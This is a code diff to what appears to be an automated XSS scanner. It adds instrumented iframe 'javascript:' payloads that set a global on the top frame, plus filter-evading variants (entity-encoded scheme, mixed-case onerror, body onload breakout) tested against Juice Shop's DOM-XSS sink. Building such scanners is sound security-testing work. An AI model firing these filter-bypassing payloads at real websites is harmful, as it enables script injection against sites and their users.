@@ -91,9 +91,26 @@ def _exec_payloads(gname: str, token: str) -> list[dict]:
     observed execution (see `xss_dom_check`)."""
     g = gname
     inst = f"window['{g}']='{token}'"   # instrumented readback side-effect
+    # iframe `javascript:` URIs execute in the IFRAME's window, not the top
+    # document's — so the instrumented write must target `top[...]` (same-origin:
+    # a `javascript:` URI inherits the embedding document's origin) or the global
+    # lands on the invisible child frame and the top-frame read-back never sees it.
+    inst_top = f"top['{g}']='{token}'"
     return [
         # canonical SPA innerHTML DOM-XSS — bare, uncontaminated (detector match)
         {"label": "iframe-js", "payload": f'<iframe src="javascript:{_ALERT}">'},
+        # INSTRUMENTED twin of the canonical vector: the Angular/trustAsHtml
+        # innerHTML sink (Juice Shop DOM-XSS search) reliably executes the iframe
+        # `javascript:` URI, but the bare form confirms ONLY via the fragile
+        # dialog_fired channel. This twin runs the robust global-set side-effect
+        # INSIDE the javascript: URI — writing `top[...]` (a `javascript:` URI runs
+        # in the CHILD frame's window, so the write must target the top frame the
+        # read-back reads) and deliberately firing NO alert (an open dialog blocks
+        # Runtime.evaluate and can wedge the read-back). So the vector that actually
+        # EXECUTES on this sink type confirms on the reliable global_set channel,
+        # independent of dialog capture. The bare `iframe-js` above keeps the alert
+        # for detector/victim substring-match + real-world PoC.
+        {"label": "iframe-js-global", "payload": f'<iframe src="javascript:{inst_top};void 0">'},
         # attribute-break then the same canonical iframe
         {"label": "attr-iframe-js", "payload": f'"><iframe src="javascript:{_ALERT}">'},
         # svg onload — instrumented twin (global-set) + alert, runs via innerHTML
@@ -122,6 +139,7 @@ def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
     entry is another navigation."""
     g = gname
     inst = f"window['{g}']='{token}'"
+    inst_top = f"top['{g}']='{token}'"   # iframe js: URI runs in the child frame
     return [
         # mixed-case img onerror — instrumented twin + alert
         {"label": "waf-case-img", "payload": f'"><ImG sRc=x OnErRoR="{inst};{_ALERT}">'},
@@ -131,6 +149,12 @@ def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
         {"label": "waf-slash-iframe", "payload": f'<iframe/src="javascript:{_ALERT}">'},
         # HTML-entity-encoded scheme colon — defeats a literal `javascript:` filter
         {"label": "waf-entity-scheme", "payload": '<iframe src="javascript&colon;alert(`xss`)">'},
+        # INSTRUMENTED entity-encoded twin: the encoded-scheme iframe that reaches
+        # the canonical Angular/trustAsHtml sink past a literal-`javascript:` filter,
+        # carrying the robust global-set side-effect (not only an alert) so it
+        # confirms on the reliable channel when dialogs are suppressed.
+        {"label": "waf-entity-scheme-global",
+         "payload": f'<iframe src="javascript&colon;{inst_top};void 0">'},
         # body/onload page-level breakout (for a full-document reflection sink)
         {"label": "waf-body-onload", "payload": f'"><body onload="{inst};{_ALERT}">'},
     ]
